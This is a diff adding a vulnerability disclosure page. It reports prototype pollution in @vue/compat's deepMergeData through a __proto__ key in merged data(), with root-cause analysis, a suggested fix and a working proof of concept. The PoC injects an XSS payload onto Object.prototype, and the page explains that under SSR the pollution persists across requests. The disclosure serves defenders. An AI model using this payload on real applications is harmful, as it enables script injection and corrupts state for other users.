@@ -1,0 +1,108 @@
+---
+title: "Prototype pollution in @vue/compat deepMergeData via __proto__"
+description: "Vue compat finding: deepMergeData prototype pollution via __proto__ in merged data()."
+tested: "@vue/compat 3.5.46"
+published: "2026-11-24"
+illustration: "merge"
+shortTitle: "Vue data merging"
+titleHtml: "Prototype pollution in <code>@vue/compat</code> deepMergeData via <code>__proto__</code> in merged data()"
+listTitle: "Prototype pollution in @vue/compat deepMergeData via __proto__ in merged data()"
+order: 2
+toc:
+  - id: summary
+    label: "Summary"
+  - id: details
+    label: "Details"
+  - id: proof-of-concept
+    label: "Proof of concept"
+  - id: impact
+    label: "Impact"
+---
+
+<section id="summary">
+
+<h2><a href="#summary">Summary</a></h2>
+
+`@vue/compat`'s Vue-2 data merge (`deepMergeData`) writes attacker-controlled keys onto `Object.prototype` when a component merges untrusted JSON containing a `__proto__` key into its `data()`. Global, zero-click, and under SSR it persists across requests in the Node process. Leads to XSS and broader state corruption. High severity (CVSS 7.2).
+
+</section>
+
+<section id="details">
+
+<h2><a href="#details">Details</a></h2>
+
+The compat data merge decides whether to recurse using `key in to`, an inherited check. For key `"__proto__"` this is true on any plain object, and `to["__proto__"]` evaluates to `Object.prototype` itself. `isPlainObject` passes for both sides, so the function recurses with `Object.prototype` as the target and writes every attacker key onto it.
+
+Source:
+
+```
+packages/runtime-core/src/compat/data.ts
+(shipped as @vue/compat/dist/vue.cjs.js:7269)
+```
+
+```
+function deepMergeData(to, from) {
+  for (const key in from) {
+    const toVal = to[key];
+    const fromVal = from[key];
+    if (key in to && isPlainObject(toVal) && isPlainObject(fromVal)) {
+      warnDeprecation("OPTIONS_DATA_MERGE", null, key);
+      deepMergeData(toVal, fromVal);
+    } else {
+      to[key] = fromVal;
+    }
+  }
+  return to;
+}
+```
+
+Reachable because compat MODE 2 enables `OPTIONS_DATA_MERGE` by default, and `JSON.parse` keeps `__proto__` as an own enumerable property. The realistic shape is a component spreading fetched JSON into `data()` over a mixin-provided base (the fetched data is the `from` side). Note: the payload must be delivered via object spread `{ ...json }` or an equivalent that preserves `__proto__` as an own property; `Object.assign` triggers the `__proto__` setter and loses it.
+
+Suggested fix: skip `"__proto__"`/`"constructor"`/`"prototype"` before the recursion test, and replace `key in to` with `hasOwn(to, key)`. The key skip is required even with `hasOwn`, or the else branch still hits the `__proto__` setter.
+
+Confirmed on 3.5.46; the same code is present on main. I have not individually tested versions below 3.5.46.
+
+</section>
+
+<section id="proof-of-concept">
+
+<h2><a href="#proof-of-concept">Proof of concept</a></h2>
+
+Node reproduction (real `@vue/compat@3.5.46`, jsdom):
+
+```
+const { JSDOM } = require('jsdom')
+const dom = new JSDOM('<div id="app"></div>')
+global.window = dom.window
+global.document = dom.window.document
+global.navigator = dom.window.navigator
+const Vue = require('@vue/compat')
+
+const apiResponse = JSON.parse(
+  '{"user":"x","__proto__":{"innerHTML":"<img src=x onerror=alert(1)>","polluted":"pwned"}}'
+)
+const baseMixin = { data() { return { session: { theme: 'light' } } } }
+const Page = {
+  mixins: [baseMixin],
+  data() { return { ...apiResponse, session: { locale: 'en' } } },
+  template: '<div id="out">mounted</div>',
+}
+Vue.createApp(Page).mount('#app')
+
+console.log(({}).polluted)           // "pwned"
+console.log(Object.prototype.innerHTML) // "<img src=x onerror=alert(1)>"
+```
+
+Result: `Object.prototype` carries attacker-chosen own enumerable properties after mount. The `OPTIONS_DATA_MERGE` deprecation warning fires but does not stop the write.
+
+Browser (same `@vue/compat` build): after the pollution, Vue's element mount loop (`for (const key in props)`) assigns the inherited `innerHTML` to a real element and the `<img onerror>` executes with no interaction.
+
+</section>
+
+<section id="impact">
+
+<h2><a href="#impact">Impact</a></h2>
+
+Prototype pollution (CWE-1321) leading to XSS and application-state corruption. Affects apps using `@vue/compat` in MODE 2 that merge untrusted JSON into `data()` over a mixin. Globally pollutes `Object.prototype` in the process; every object afterward inherits the injected keys. Under SSR the pollution persists across requests in the Node worker, so one poisoned request affects every subsequent visitor until restart.
+
+</section>
